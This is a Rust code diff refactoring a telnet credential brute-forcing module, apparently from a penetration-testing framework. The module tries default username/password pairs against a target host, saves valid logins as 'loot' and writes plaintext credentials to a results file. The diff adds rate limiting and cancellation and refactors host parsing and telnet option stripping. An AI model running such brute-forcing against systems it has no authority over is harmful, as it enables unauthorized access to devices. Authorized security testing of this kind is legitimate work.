@@ -112,27 +112,14 @@ pub(crate) async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
         .context("telnet_hose requires a single-host target")?;
     // The scheduler hands us one host per call. We try every (port, cred)
     // pair against this single host and emit findings on first success.
-    let host = host_only(target);
-    let port_override = explicit_port(target);
+    let (host, parsed_port) = crate::utils::creds_helper::parse_host_port(target, 0)?;
     let mut outcome = ModuleOutcome::ok();
 
-    let ports: Vec<u16> = match port_override {
-        Some(p) => vec![p],
-        None => TELNET_PORTS.to_vec(),
+    let ports: Vec<u16> = if parsed_port != 0 {
+        vec![parsed_port]
+    } else {
+        TELNET_PORTS.to_vec()
     };
-
-    if !crate::utils::is_batch_mode() {
-        crate::mprintln!(
-            "{}",
-            format!(
-                "[*] Telnet hose vs {} on {} port(s) × {} default cred pair(s)",
-                host,
-                ports.len(),
-                TOP_CREDENTIALS.len()
-            )
-            .cyan()
-        );
-    }
 
     // Range-clamped i64 prompts converted without truncating `as` casts;
     // the fallback is the prompt default (unreachable while clamped).
@@ -173,34 +160,41 @@ pub(crate) async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
     let connect_timeout = Duration::from_millis(connect_timeout_ms);
     let login_timeout = Duration::from_millis(login_timeout_ms);
 
+    if ctx.prompt_only {
+        return Ok(ModuleOutcome::ok());
+    }
+
+    if !crate::utils::is_batch_mode() {
+        crate::mprintln!(
+            "{}",
+            format!(
+                "[*] Telnet hose vs {} on {} port(s) × {} default cred pair(s)",
+                host,
+                ports.len(),
+                TOP_CREDENTIALS.len()
+            )
+            .cyan()
+        );
+    }
+
     let mut found_any = false;
     // Every credential found during this run, for the optional results dump.
     let mut found_creds: Vec<(String, u16, String, String)> = Vec::new();
     for &port in &ports {
-        // A bare IPv6 literal (`::1`) would form the unparseable `::1:23` and then
-        // fail DNS too — bracket colon-containing hosts before resolving.
-        let host_hp = if host.contains(':') && !host.starts_with('[') {
-            format!("[{}]:{}", host, port)
-        } else {
-            crate::utils::network::format_host_port(&host, port)
-        };
-        let socket: SocketAddr = match host_hp.parse() {
-            Ok(sa) => sa,
-            Err(e) => {
-                tracing::debug!("parse socket addr failed: {e}");
-                let lookup = host_hp.clone();
-                match tokio::net::lookup_host(&lookup).await {
-                    Ok(mut iter) => match iter.next() {
-                        Some(sa) => sa,
-                        None => continue,
-                    },
-                    Err(e) => {
-                        tracing::debug!("DNS lookup failed: {e}");
-                        continue;
-                    }
+        if ctx.is_cancelled() {
+            break;
+        }
+        let socket: SocketAddr =
+            match crate::utils::network::resolve_host_port_one(&host, port).await {
+                Ok(sa) => sa,
+                Err(e) => {
+                    tracing::debug!(
+                        "resolve failed for {}: {e}",
+                        crate::utils::network::format_host_port(&host, port)
+                    );
+                    continue;
                 }
-            }
-        };
+            };
 
         // Quick TCP precheck so we don't iterate 55 cred pairs against a
         // closed port.
@@ -209,13 +203,18 @@ pub(crate) async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
         }
 
         for (user, pass) in TOP_CREDENTIALS {
+            if ctx.is_cancelled() {
+                break;
+            }
+            ctx.rate_limit(&host).await;
             match try_telnet_login_hose(&socket, user, pass, connect_timeout, login_timeout).await {
                 Ok(true) => {
+                    let host_port = crate::utils::network::format_host_port(&host, port);
                     crate::mprintln!(
                         "{}",
                         format!(
-                            "[+] valid telnet creds for {} @ {}:{} (password redacted)",
-                            user, host, port
+                            "[+] valid telnet creds for {} @ {} (password redacted)",
+                            user, host_port
                         )
                         .green()
                         .bold()
@@ -230,7 +229,7 @@ pub(crate) async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
                     match crate::loot::store_loot(
                         &host,
                         "credential",
-                        &format!("telnet {}:{}@{}:{}", user, pass, host, port),
+                        &format!("telnet {}:{}@{}", user, pass, host_port),
                         serde_json::to_string(&payload)
                             .unwrap_or_else(|e| {
                                 tracing::warn!("JSON serialization failed: {e}");
@@ -250,7 +249,7 @@ pub(crate) async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
                     outcome.findings.push(Finding {
                         target: host.clone(),
                         kind: FindingKind::Credential,
-                        message: format!("telnet login valid for {} @ {}:{}", user, host, port),
+                        message: format!("telnet login valid for {} @ {}", user, host_port),
                         // Finding data must not carry the plaintext secret;
                         // the loot payload above is the credential store copy.
                         data: Some(serde_json::json!({
@@ -300,38 +299,33 @@ pub(crate) async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
                 .await
             {
                 Ok(path) => {
-                    // Write the results the operator asked for (0600, current dir).
-                    use std::io::Write;
-                    use std::os::unix::fs::OpenOptionsExt;
-                    use std::os::unix::fs::PermissionsExt;
-                    let mut opts = std::fs::OpenOptions::new();
-                    opts.write(true).create(true).truncate(true).mode(0o600);
-                    match opts.open(&path) {
-                        Ok(mut file) => {
-                            // mode(0o600) only applies at creation; tighten an
-                            // existing file too.
-                            if let Err(e) =
-                                file.set_permissions(std::fs::Permissions::from_mode(0o600))
-                            {
-                                crate::meprintln!(
-                                    "[!] could not tighten output file permissions to 0600: {e}"
-                                );
-                            }
-                            for (host, port, user, pass) in &found_creds {
-                                if let Err(e) =
-                                    writeln!(file, "{}:{} {}:{}", host, port, user, pass)
-                                {
-                                    crate::meprintln!("[!] Write to '{}' failed: {}", path, e);
-                                }
-                            }
+                    // Write the results the operator asked for (0600, atomic write).
+                    let mut content = String::new();
+                    for (host, port, user, pass) in &found_creds {
+                        let hp = crate::utils::network::format_host_port(host, *port);
+                        content.push_str(&format!("{hp} {user}:{pass}\n"));
+                    }
+                    let path_clone = path.clone();
+                    let write_res = tokio::task::spawn_blocking(move || {
+                        crate::utils::persistence::atomic_write_private(
+                            std::path::Path::new(&path_clone),
+                            content.as_bytes(),
+                        )
+                    })
+                    .await;
+                    match write_res {
+                        Ok(Ok(())) => {
                             crate::mprintln!(
                                 "{}",
                                 format!("[+] {} result(s) saved to '{}'", found_creds.len(), path)
                                     .green()
                             );
                         }
+                        Ok(Err(e)) => {
+                            crate::meprintln!("[!] Could not write '{}': {e:#}", path);
+                        }
                         Err(e) => {
-                            crate::meprintln!("[!] Could not open '{}': {}", path, e);
+                            crate::meprintln!("[!] Save task failed for '{}': {}", path, e);
                         }
                     }
                 }
@@ -343,32 +337,6 @@ pub(crate) async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
     }
 
     Ok(outcome)
-}
-
-fn host_only(t: &str) -> String {
-    if let Some(s) = t.strip_prefix('[')
-        && let Some(end) = s.find(']')
-    {
-        return s[..end].to_string();
-    }
-    if let Some((before, after)) = t.rsplit_once(':')
-        && after.chars().all(|c| c.is_ascii_digit())
-    {
-        return before.to_string();
-    }
-    t.to_string()
-}
-
-fn explicit_port(t: &str) -> Option<u16> {
-    if let Some(s) = t.strip_prefix('[')
-        && let Some(end) = s.find(']')
-    {
-        return s[end + 1..].strip_prefix(':').and_then(|p| p.parse().ok());
-    }
-    if let Some((_, after)) = t.rsplit_once(':') {
-        return after.parse().ok();
-    }
-    None
 }
 
 // Simplified & Optimized Telnet Login for Hose
@@ -514,29 +482,39 @@ async fn do_telnet_session(
         // Telnet servers intersperse binary option negotiation (0xFF followed
         // by 1 or 2 bytes) with login banner text. from_utf8_lossy mangles
         // these into replacement characters, breaking pattern matching.
+        let data = buf.get(..n).unwrap_or(&[]);
         let cleaned: Vec<u8> = {
-            let mut out = Vec::with_capacity(n);
-            let mut i = 0;
-            while i < n {
-                if buf[i] == 0xFF && i + 1 < n {
-                    // IAC + command byte; skip 2 bytes for SB (subnegotiation
-                    // begin), else skip 2 bytes (command + option).
-                    i += 1; // skip IAC
-                    let cmd = buf[i];
-                    i += 1; // skip command
-                    if cmd == 0xFA {
-                        // SB (subnegotiation begin)
-                        // Skip until IAC SE (0xFF 0xF0) or end of buffer
-                        while i + 1 < n {
-                            if buf[i] == 0xFF && buf[i + 1] == 0xF0 {
-                                i += 2;
-                                break;
+            let mut out = Vec::with_capacity(data.len());
+            let mut i = 0usize;
+            while let Some(&byte) = data.get(i) {
+                if byte == 0xFF {
+                    if let Some(&cmd) = data.get(i + 1) {
+                        i += 2; // skip IAC + command
+                        if cmd == 0xFA {
+                            // SB (subnegotiation begin)
+                            // Skip until IAC SE (0xFF 0xF0) or end of buffer
+                            let mut found_se = false;
+                            while let (Some(&b0), Some(&b1)) = (data.get(i), data.get(i + 1)) {
+                                if b0 == 0xFF && b1 == 0xF0 {
+                                    i += 2;
+                                    found_se = true;
+                                    break;
+                                }
+                                i += 1;
                             }
+                            if !found_se {
+                                i = data.len();
+                            }
+                        } else if (0xFB..=0xFE).contains(&cmd) && data.get(i).is_some() {
+                            // WILL / WONT / DO / DONT take a 1-byte option argument.
                             i += 1;
                         }
+                    } else {
+                        out.push(byte);
+                        i += 1;
                     }
                 } else {
-                    out.push(buf[i]);
+                    out.push(byte);
                     i += 1;
                 }
             }
